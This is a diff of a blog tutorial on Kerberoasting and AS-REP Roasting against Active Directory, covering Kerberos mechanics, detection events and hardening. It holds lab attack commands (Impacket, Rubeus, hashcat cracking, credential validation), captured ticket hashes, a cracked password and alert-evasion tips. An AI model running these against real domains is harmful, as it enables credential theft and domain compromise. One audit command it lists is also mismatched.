@@ -1,6 +1,6 @@
 ---
 title: "Attacking Active Directory Authentication: Kerberoasting & AS-REP Roasting"
-description: "In my previous article on Domain Authentication, I explored how Kerberos and NTLM work in Active Directory, including their authentication flows and key security..."
+description: "Deep technical analysis of Kerberoasting (T1558.003) and AS-REP Roasting (T1558.004): SPN architecture, Kerberos ticket encryption (RC4 etype 23 vs AES etype 17/18), Linux & Windows workflows, Event IDs 4768/4769/4771, and mitigations."
 pubDate: 2026-10-22
 category: "Active Directory"
 difficulty: "intermediate"
@@ -11,100 +11,74 @@ series: "Active Directory"
 part: 2
 ---
 
-In my [previous article on Domain Authentication](https://medium.com/@nimeshnakum3/active-directory-under-the-hood-what-actually-happens-during-domain-authentication-d87e35bcccb7), I explored how Kerberos and NTLM work in Active Directory, including their authentication flows and key security differences.
+In [Active Directory Under the Hood: What Actually Happens During Domain Authentication](/blog/active-directory-domain-authentication/), we traced how Kerberos and NTLM establish identity inside a domain. This article examines two protocol-level attacks that abuse legitimate Kerberos ticket exchanges to recover plaintext passwords offline: **Kerberoasting** (`MITRE T1558.003`) and **AS-REP Roasting** (`MITRE T1558.004`).
 
-Understanding these protocols is an important first step, but it is equally important to understand how their underlying mechanisms can be abused when an Active Directory environment is misconfigured or uses weak credentials.
+Both attacks avoid live password spraying (and therefore avoid account lockout policies), because password guessing happens completely offline against encrypted ticket material issued by the Key Distribution Center (KDC).
 
-In this article, we will focus on two Kerberos-related attack techniques: **Kerberoasting and AS-REP Roasting**. Both can allow an attacker to obtain authentication-related material and attempt to recover account passwords through offline password cracking, but they target different parts of the Kerberos authentication process and rely on different conditions.
+---
 
-To keep the discussion practical, I will examine both techniques from the perspective of **Windows and Linux attack hosts**, using controlled lab environments to explore the attack workflow, prerequisites, security implications, and defensive measures.
+## Kerberoasting: Protocol & Cryptographic Mechanics
 
-The objective is not just to understand how these attacks work, but also to recognize the Active Directory configurations that make them possible and how defenders can reduce the associated risks.
+Kerberoasting targets **user accounts configured with Service Principal Names (SPNs)**—commonly service accounts running SQL Server, web apps, backup agents, or monitoring platforms.
 
-Let's start with Kerberoasting.
+### What Is a Service Principal Name (SPN)?
 
-## Kerberoasting
+An SPN uniquely maps a service instance to the Active Directory account under whose security context the service runs, stored in the multi-valued `servicePrincipalName` LDAP attribute:
 
-**Kerberoasting** is a post-exploitation attack technique targeting the Kerberos authentication protocol, enabling adversaries to extract encrypted service account credentials from Active Directory.
+```text
+<service-class>/<host>[:<port>][/<service-name>]
+```
 
-In such an attack, an authenticated domain user requests a Kerberos ticket for a Service Principal Name (SPN). The retrieved Kerberos ticket is encrypted using a hash derived from the service account’s password. The adversary then works offline to crack the password hash, often using brute-force techniques.
+*Correction note on common summaries:* The port component is **optional** (not mandatory). It is required only when a service runs on a non-standard port or when multiple instances share the same host (for example, `MSSQLSvc/db01.corp.local:1433`). Standard HTTP/CIFS SPNs omit the port (e.g., `HTTP/intranet.corp.local`).
 
-Once the plaintext credentials of the service account are obtained, the adversary can impersonate the account owner and inherit access to any systems, assets, or networks granted to the compromised account.
+### Why Service Tickets Can Be Cracked Offline
 
-**Now first let's understand what actually SPN is ?**
+During standard Kerberos authentication, any authenticated domain user with a valid Ticket Granting Ticket (TGT) may request a **Ticket Granting Service (TGS)** ticket for any registered SPN:
 
- SPNs are unique identifiers that Kerberos uses to map a service instance to a service account in whose context the service is running.
- 
-**Kerberos authentication** uses SPNs to associate a service instance with a service sign-in account. Doing so allows a client application to request service authentication for an account even if the client doesn't have the account name.
+```text
+[Client w/ TGT] ──TGS-REQ (SPN)──> [KDC / Domain Controller]
+                                        ├─ Looks up SPN -> finds owning account
+                                        ├─ Generates client-service session key
+                                        ├─ Encrypts service ticket EncPart with
+                                        │  the SERVICE ACCOUNT's long-term key
+[Client] <────────TGS-REP (ST)─────────┘
+```
 
-The structure of an SPN consists of three (3) main parts: 
-- **Service Class**: the service type, i.e., _SQL, Web, Exchange, File,_ etc.
-- **Host** where the service is usually running in the format of **FQDN** _(Fully Qualified Domain Name)_
-- **port number**.
+1. Because the KDC does **not** verify whether the requesting user actually has permission to *use* the target service before issuing the ticket (authorization is enforced later by the target service using the embedded Privilege Attribute Certificate / PAC), **any domain user** can request a TGS for any SPN.
+2. Inside the `TGS-REP`, the service ticket's encrypted portion (`enc-part`) is encrypted using a **symmetric key derived from the service account's password hash**.
+3. The attacker extracts that ciphertext locally and tests candidate passwords offline: derive the candidate key, attempt decryption, and check whether the Kerberos ASN.1 structure/checksum validates.
 
-For example, below, the Microsoft SQL service runs on the  host on port 1443.
+![Kerberoasting flow diagram](/images/vault/pasted-image-20261022223512.png)
 
-The SPN is `MSSQLSvc/hackycorp.local:1433`
+### Encryption Types Matter: RC4 (`etype 23`) vs AES (`etype 17/18`)
 
+The encryption algorithm negotiated for the service ticket dramatically changes cracking speed:
 
-### Why we should use this Attack ?
+| Encryption Type | `etype` | Key Derivation | Hashcat Mode | Relative Cracking Speed |
+|---|---|---|---|---|
+| **RC4-HMAC** | `23` (`0x17`) | Directly uses NT hash (`MD4(UTF-16LE(password))`) — no salt, no stretching | `13100` | Very fast (billions/sec on modern GPUs) |
+| **AES-128-CTS-HMAC-SHA1-96** | `17` (`0x11`) | PBKDF2-HMAC-SHA1 (`4096` iterations) with salt `DOMAIN.LOCALusername` | `19600` | Much slower (thousands of times slower than RC4) |
+| **AES-256-CTS-HMAC-SHA1-96** | `18` (`0x12`) | PBKDF2-HMAC-SHA1 (`4096` iterations) with salt `DOMAIN.LOCALusername` | `19700` | Much slower (thousands of times slower than RC4) |
 
-in order to understand this concept , let's take a scenario , where you are performing a penetration testing on a company let's call it as `hackycorp.local` with the team of yours . And one of the your team member get's creds of the any domain joined account with any other attack types or from the dark web any how . 
+If an attacker requests `RC4-HMAC` and the target account does **not** enforce AES-only via `msDS-SupportedEncryptionTypes`, the DC may issue a downgrade ticket encrypted with `etype 23`—making weak passwords trivially recoverable offline.
 
-Now we have creds of a domain joined account . even though it's just a low privileged user. 
+### Why Service Accounts Are High-Value Targets
 
-Depending on our position in a network, this attack can be performed in multiple ways:
+- Legacy human-managed service accounts frequently reuse static passwords that do not expire.
+- Administrators often over-privilege them (local admin on multiple servers or even membership in Domain Admins).
+- **Important nuance:** Computer accounts (`$`) and Group Managed Service Accounts (gMSAs) also carry SPNs, but their passwords are automatically generated 120–240 byte random secrets rotated regularly—making them practically immune to offline dictionary cracking.
 
-- From a non-domain joined Linux host using valid domain user credentials.
-- From a domain-joined Linux host as root after retrieving the keytab file.
-- From a domain-joined Windows host authenticated as a domain user.
-- From a domain-joined Windows host with a shell in the context of a domain account.
-- As SYSTEM on a domain-joined Windows host.
-- From a non-domain joined Windows host using [runas](https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2012-r2-and-2012/cc771525\(v=ws.11\)) /netonly.
+---
 
-Before digging deeper into Kerberoasting attacks and how they work, one should understand the architecture of service accounts.
+## Practical Demonstration: Kerberoasting
 
-- Service account passwords are the same length and do not expire.
-- Most service accounts have elevated permission and are often members of highly privileged groups like Domain Admins providing full admin rights to AD.
-- Cracking the service account passwords enables attackers to exploit the Kerberos mechanism and compromise the entire AD domain.
+### 1. From a Linux Attack Host (`Impacket`)
 
-so that service accounts are the most obivious targets for us , to either elevate our privilege or get establish the persistance . 
+Assuming valid low-privileged domain credentials (`HACKYCORP.LOCAL/bob`) and network reachability to TCP `389` (LDAP) and `88` (Kerberos) on the Domain Controller (`172.16.15.150`):
 
-Now let's understand how this works . 
+**Step 1 — Enumerate accounts with SPNs**
 
-#### How it Works ?
-
-below is the visual representation of the kerberoasting attack . (taken from the sentialOne's blog)
-
-
-![Attacking Active Directory Authentication: Kerberoasting & AS-REP Roasting Screenshot](/images/vault/pasted-image-20261022223512.png)
-
-
-Overall, here are the steps that are commonly used in Kerberoasting attacks:
-
-1. The attacker obtains the necessary permissions to request service tickets from the Kerberos authentication service. This can be done by compromising a legitimate user’s account with the appropriate permissions.
-2. The attacker uses the compromised account to request a large number of service tickets from the Kerberos authentication service.
-3. The Kerberos authentication service issues the requested service tickets to the attacker.
-4. The attacker uses specialized tools to crack the passwords associated with the service tickets.
-5. Once the passwords have been cracked, the attacker gains access to the accounts associated with the service tickets.
-6. The attacker can now use the compromised accounts to gain unauthorized access to sensitive information or to carry out other malicious activities.
-7. The attacker continues to repeat this process, obtaining additional service tickets and cracking the passwords associated with them to gain access to more accounts.
-8. The attacker can use the compromised accounts to gain further network access and carry out more advanced attacks, such as moving laterally within the network or deploying malware.
-
-
-### Let's Perform it Practically
-
-#### Kerberoasting From the Linux Attack Host
-
-From the previous assumed scenario , Now we have creds of the a user called `bob` .Our goal is to escalate our privileges to an administrator by cracking the **bob** service ticket hash.
-
-
-**Step 1 : Listing SPN Accounts with GetUserSPNs.py**
-
-We first need to identify all the running services mapped to the service account and their privileges through the SPN attribute.
-
-to do so , we can use a tool called GetUserSPNs.py from the Impacket's toolkit . 
-
+`GetUserSPNs.py` queries LDAP with the filter `(&(servicePrincipalName=*)(UserAccountControl:1.2.840.113556.1.4.803:=512)(!(UserAccountControl:1.2.840.113556.1.4.803:=2)))` to return enabled user accounts with SPNs:
 
 ```bash
 attacker@kali[/]$ GetUserSPNs.py -dc-ip 172.16.15.150 HACKYCORP.LOCAL/bob
@@ -114,102 +88,145 @@ Impacket v0.9.25.dev1+20220208.122405.769c3196 - Copyright 2021 SecureAuth Corpo
 Password:
 ServicePrincipalName                           Name               MemberOf                                                                                  PasswordLastSet             LastLogon  Delegation 
 ---------------------------------------------  -----------------  ----------------------------------------------------------------------------------------  --------------------------  ---------  ----------
-backupjob/veam001.hackycorp.local          BACKUPAGENT        CN=Domain Admins,CN=Users,DC=HACKYCORP,DC=LOCAL                                       2022-02-15 17:15:40.842452  <never>               
-sts/hackycorp.local                        SOLARWINDSMONITOR  CN=Domain Admins,CN=Users,DC=HACKYCORP,DC=LOCAL                                       2022-02-15 17:14:48.701834  <never>               
-MSSQLSvc/SPSJDB.hackycorp.local:1433       sqlprod            CN=Dev Accounts,CN=Users,DC=HACKYCORP,DC=LOCAL                                        2022-02-15 17:09:46.326865  <never>               
-MSSQLSvc/SQL-CL01-01hackycorp.local:49351  sqlqa              CN=Dev Accounts,CN=Users,DC=HACKYCORP,DC=LOCAL                                        2022-02-15 17:10:06.545598  <never>      
-...         
+backupjob/veam001.hackycorp.local              BACKUPAGENT        CN=Domain Admins,CN=Users,DC=HACKYCORP,DC=LOCAL                                           2022-02-15 17:15:40.842452  <never>               
+sts/hackycorp.local                            SOLARWINDSMONITOR  CN=Domain Admins,CN=Users,DC=HACKYCORP,DC=LOCAL                                           2022-02-15 17:14:48.701834  <never>               
+MSSQLSvc/SPSJDB.hackycorp.local:1433           sqlprod            CN=Dev Accounts,CN=Users,DC=HACKYCORP,DC=LOCAL                                            2022-02-15 17:09:46.326865  <never>               
+MSSQLSvc/SQL-CL01-01hackycorp.local:49351      sqlqa              CN=Dev Accounts,CN=Users,DC=HACKYCORP,DC=LOCAL                                            2022-02-15 17:10:06.545598  <never>      
 ```
 
-We can now pull all TGS tickets for offline processing using the `-request` flag. The TGS tickets will be output in a format that can be readily provided to Hashcat or John the Ripper for offline password cracking attempts.
+Look closely at `PasswordLastSet` (older passwords are more likely to be weak), `MemberOf` (impact if cracked), and `Delegation`.
 
-**Step 2:  Requesting all TGS Tickets**
+**Step 2 — Request TGS ticket(s) in crackable format**
 
-
-we can request the TGS for all of these SPNs using following command :
+Request all SPNs with `-request`, or target one specific account with `-request-user` (quieter—generates a single `4769` event instead of dozens) and save directly with `-outputfile`:
 
 ```bash
- GetUserSPNs.py -dc-ip 172.16.15.150 HACKYCORP.LOCAL/bob -request 
+# All SPNs:
+GetUserSPNs.py -dc-ip 172.16.15.150 HACKYCORP.LOCAL/bob -request
+
+# Single targeted account saved to file:
+GetUserSPNs.py -dc-ip 172.16.15.150 HACKYCORP.LOCAL/bob -request-user sqldev -outputfile sqldev_tgs
 ```
 
-we can also request TGS for specific user also :
+*(Note on preserved lab outputs: the sanitized command examples above reference `HACKYCORP.LOCAL`, while the pasted capture below reflects the original HTB/Academy `INLANEFREIGHT.LOCAL` reference output.)*
 
-```bash
-GetUserSPNs.py -dc-ip 172.16.15.150 HACKYCORP.LOCAL/bob -request-user sqldev
- 
-Impacket v0.9.25.dev1+20220208.122405.769c3196 - Copyright 2021 SecureAuth Corporation
-
-Password:
-ServicePrincipalName                           Name    MemberOf                                             PasswordLastSet             LastLogon  Delegation 
----------------------------------------------  ------  ---------------------------------------------------  --------------------------  ---------  ----------
-MSSQLSvc/DEV-PRE-SQL.hackycorp.local:1433  sqldev  CN=Domain Admins,CN=Users,DC=INLANEFREIGHT,DC=LOCAL  2022-02-15 17:13:31.639334  <never>               
-
-
+```text
 $krb5tgs$23$*sqldev$INLANEFREIGHT.LOCAL$INLANEFREIGHT.LOCAL/sqldev*$4ce5b71188b357b26032321529762c8a$1bdc5810b36c8e485ba08fcb7ab273f778115...
 ```
 
-**Step 3 : Saving the TGS to output file :**
+**Step 3 — Crack offline with Hashcat (`-m 13100` for RC4 `etype 23`)**
 
 ```bash
-attacker@kali[/]$ GetUserSPNs.py -dc-ip 172.16.15.150 HACKYCORP.LOCAL/bob -request-user sqldev -outputfile sqldev_tgs
+attacker@kali[/]$ hashcat -m 13100 sqldev_tgs /usr/share/wordlists/rockyou.txt
 
-Impacket v0.9.25.dev1+20220208.122405.769c3196 - Copyright 2021 SecureAuth Corporation
-
-Password:
-ServicePrincipalName                           Name    MemberOf                                             PasswordLastSet             LastLogon  Delegation 
----------------------------------------------  ------  ---------------------------------------------------  --------------------------  ---------  ----------
-MSSQLSvc/DEV-PRE-SQL.inlanefreight.local:1433  sqldev  CN=Domain Admins,CN=Users,DC=HACKYCORP,DC=LOCAL  2022-02-15 17:13:31.639334  <never>
-```
-
-
-Here we've written the TGS ticket for the `sqldev` user to a file named `sqldev_tgs`. Now we can attempt to crack the ticket offline using Hashcat hash mode `13100`
-
-
-**Step 4 : Cracking the ticket Offline with the HashCat**
-
-```bash
-attacker@kali[/]$ hashcat -m 13100 sqldev_tgs /usr/share/wordlists/rockyou.txt 
-
-hashcat (v6.1.1) starting...
-
-<SNIP>
-
-$krb5tgs$23$*sqldev$INLANEFREIGHT.LOCAL$INLANEFREIGHT.LOCAL/sqldev*$81f3efb5827a05f6ca196990e67bf751$f0f5fc941f17458eb17b01df6eeddce8a0f6b3c605112c5a71d5f66b976049de4b0d173100edaee42cb...ba1f0577306555b2cbdf036c5824ccffa1c880e2196c0432bc46da9695a925d47febd3be10104dd86877c90e02cb0113a38ea4b7e4483a7b18b15587524d236d5c67175f7142cc75b1ba05b2395e4e85262365044d272876f500cb511001850a390880d824aec2c452c727beab71f56d8189440ecc3915c148a38eac06dbd27fe6817ffb1404c1f:==🔴database!==
-                                                 
 Session..........: hashcat
 Status...........: Cracked
 Hash.Name........: Kerberos 5, etype 23, TGS-REP
-Hash.Target......: $krb5tgs$23$*sqldev$INLANEFREIGHT.LOCAL$INLANEFREIG...404c1f
-Time.Started.....: Tue Feb 15 17:45:29 2022, (10 secs)
-Time.Estimated...: Tue Feb 15 17:45:39 2022, (0 secs)
-Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
-Guess.Queue......: 1/1 (100.00%)
 Speed.#1.........:   821.3 kH/s (11.88ms) @ Accel:64 Loops:1 Thr:64 Vec:8
 Recovered........: 1/1 (100.00%) Digests
-Progress.........: 8765440/14344386 (61.11%)
-Rejected.........: 0/8765440 (0.00%)
-Restore.Point....: 8749056/14344386 (60.99%)
-Restore.Sub.#1...: Salt:0 Amplifier:0-1 Iteration:0-1
-Candidates.#1....: davius07 -> darten170
-
-Started: Tue Feb 15 17:44:49 2022
-Stopped: Tue Feb 15 17:45:41 2022
+# Recovered plaintext: database!
 ```
 
-
-We've successfully cracked the user's password as `database!`. From here, we could perform post-exploitation and continue to enumerate the domain for other paths to compromise and other notable flaws and misconfigurations.
-
-##### Testing Authentication against a Domain Controller
+**Step 4 — Validate recovered credentials**
 
 ```bash
-attacker@kali[/]$ sudo crackmapexec smb 172.16.15.150 -u sqldev -p database!
-
-SMB         172.16.15.150      445    ACADEMY-EA-DC01  [*] Windows 10.0 Build 17763 x64 (name:ACADEMY-EA-DC01) (domain:INLANEFREIGHT.LOCAL) (signing:True) (SMBv1:False)
+attacker@kali[/]$ netexec smb 172.16.15.150 -u sqldev -p 'database!'
+# (Original capture used legacy crackmapexec:)
 SMB         172.16.15.150      445    ACADEMY-EA-DC01  [+] INLANEFREIGHT.LOCAL\sqldev:database! (Pwn3d!)
 ```
 
-#### Kerberoasting From the Linux Attack Host
+### 2. From a Windows Attack Host
 
-Now that we already have understood the actual attack , Now here i only showing the attack in action using windows as attack host . 
+On a domain-joined Windows host (or from a non-joined host using `runas /netonly /user:DOMAIN\user cmd.exe`), operators can request service tickets natively or with `Rubeus`:
 
-Step 1:
+```powershell
+# Option A: Rubeus (targets AES or RC4; /nowrap outputs clean single-line hashes)
+.\Rubeus.exe kerberoast /outfile:hashes.txt /nowrap
+
+# Target a single account with /user: and request OPSEC-aware AES only
+.\Rubeus.exe kerberoast /user:sqldev /aes /nowrap
+
+# Option B: Built-in .NET API (no external offensive binary required)
+Add-Type -AssemblyName System.IdentityModel
+New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList "MSSQLSvc/DEV-PRE-SQL.hackycorp.local:1433"
+# Extract cached ticket afterward with Rubeus dump /service:MSSQLSvc or Mimikatz
+```
+
+*(Flag breakdown: `/nowrap` prevents line breaks that break Hashcat parsing; `/aes` avoids triggering RC4 downgrade alerts (`0x17`) at the cost of slower offline cracking.)*
+
+---
+
+## AS-REP Roasting (`T1558.004`): Missing Pre-Authentication
+
+While Kerberoasting requires **valid domain credentials** to obtain a TGT first, **AS-REP Roasting** targets accounts with the **`DONT_REQ_PREAUTH` (`0x400000` / `4194304`)** flag enabled in `userAccountControl`.
+
+### Why Pre-Authentication Exists
+
+Normally (RFC 4120), a client initiating `AS-REQ` must prove knowledge of its password by sending a **timestamp encrypted with its own long-term key** (`PA-ENC-TIMESTAMP`). The KDC decrypts and verifies the timestamp before returning an `AS-REP`.
+
+When *"Do not require Kerberos preauthentication"* is checked on an account:
+
+```text
+[Unauthenticated Attacker] ──AS-REQ (no pre-auth timestamp)──> [KDC / DC]
+                                                                  ├─ Sees DONT_REQ_PREAUTH set
+                                                                  ├─ Encrypts AS-REP enc-part with
+                                                                  │  user's long-term password key
+[Attacker] <──────────────────AS-REP (crackable blob)────────────┘
+```
+
+Because **no password proof is required**, any unauthenticated host that knows a valid username with `DONT_REQ_PREAUTH` can request an `AS-REP` and crack it offline—again with **zero failed-logon attempts** or account lockouts.
+
+### Practical AS-REP Roasting Workflow
+
+```bash
+# Linux — unauthenticated using a candidate username list:
+GetNPUsers.py HACKYCORP.LOCAL/ -usersfile users.txt -dc-ip 172.16.15.150 -format hashcat -outputfile asrep.hashes
+
+# Linux — authenticated LDAP enumeration (finds all flagged accounts automatically):
+GetNPUsers.py HACKYCORP.LOCAL/bob:'Password123' -dc-ip 172.16.15.150 -request -format hashcat -outputfile asrep.hashes
+
+# Crack offline with Hashcat mode 18200 (Kerberos 5, etype 23, AS-REP)
+hashcat -m 18200 asrep.hashes /usr/share/wordlists/rockyou.txt
+```
+
+```powershell
+# Windows — Rubeus
+.\Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt /nowrap
+```
+
+---
+
+## Detection, Investigation & Event Telemetry
+
+Both attacks leave distinct fingerprints in **Domain Controller Security Event Logs** (ensure Advanced Audit Policy enables *Audit Kerberos Authentication Service* and *Audit Kerberos Service Ticket Operations*):
+
+| Event ID | Source | Attack Signal | Important Caveats |
+|---|---|---|---|
+| **4769** | DC Security Log | **Kerberoasting:** `TicketEncryptionType = 0x17` (RC4) for a non-machine `ServiceName` (`!*$`), especially spikes across many SPNs from one `IpAddress` in seconds | Legacy apps using RC4 cause false positives; combine with `ServiceName` rarity and `TicketOptions 0x40810000` |
+| **4768** | DC Security Log | **AS-REP Roasting:** `PreAuthType = 0` (no pre-auth) + `TicketEncryptionType = 0x17` | Baseline legitimate accounts with `DONT_REQ_PREAUTH` and remove the flag wherever possible |
+| **4771** | DC Security Log | Failed pre-auth during normal Kerberos username enumeration (not present for valid `DONT_REQ_PREAUTH` hits) | Helps spot preceding password/username discovery |
+| **LDAP Audit (1644)** | Directory Service | Queries matching `(servicePrincipalName=*)` or `(userAccountControl:1.2.840.113556.1.4.803:=4194304)` | Requires Directory Service diagnostics enabled |
+
+A high-precision deception control is a **honey-SPN account**: a standard disabled-or-restricted user account carrying a realistic SPN (`MSSQLSvc/...`) and a 60+ character random password that no legitimate application ever requests. Any `4769` event targeting that SPN is an immediate, zero-false-positive alert.
+
+---
+
+## Mitigations & Hardening
+
+1. **Migrate to Group Managed Service Accounts (gMSAs):** AD automatically generates and rotates 240-byte cryptographically random passwords, eliminating practical offline cracking.
+2. **Enforce strong passwords for human-managed service accounts:** Minimum 25+ random characters if a gMSA is unsupported.
+3. **Disable RC4-HMAC (`etype 23`):** Set `msDS-SupportedEncryptionTypes` to AES-128/AES-256 only (`0x18`) on service accounts and enforce AES-only via Group Policy where legacy dependencies allow.
+4. **Remove `DONT_REQ_PREAUTH`:** Regularly audit AD for accounts with `userAccountControl` bit `0x400000` set (`Search-ADAccount -AccountExpiring` / `Get-ADUser -Filter 'DoesNotRequirePreAuth -eq $true'`).
+5. **Apply least privilege:** Service accounts should never sit in Domain Admins, Enterprise Admins, or broad server-admin groups.
+
+---
+
+## References
+
+- RFC 4120 — [The Kerberos Network Authentication Service (V5)](https://www.rfc-editor.org/rfc/rfc4120)
+- RFC 4757 — [The RC4-HMAC Kerberos Encryption Types Used by Microsoft Windows](https://www.rfc-editor.org/rfc/rfc4757)
+- Microsoft Learn — [Service Principal Names (SPNs)](https://learn.microsoft.com/en-us/windows/win32/ad/service-principal-names)
+- Microsoft Learn — [Event ID 4769: A Kerberos service ticket was requested](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4769)
+- Microsoft Learn — [Event ID 4768: A Kerberos authentication ticket (TGT) was requested](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4768)
+- Microsoft Learn — [Group Managed Service Accounts Overview](https://learn.microsoft.com/en-us/windows-server/security/group-managed-service-accounts/group-managed-service-accounts-overview)
+- MITRE ATT&CK — [T1558.003: Kerberoasting](https://attack.mitre.org/techniques/T1558/003/) & [T1558.004: AS-REP Roasting](https://attack.mitre.org/techniques/T1558/004/)
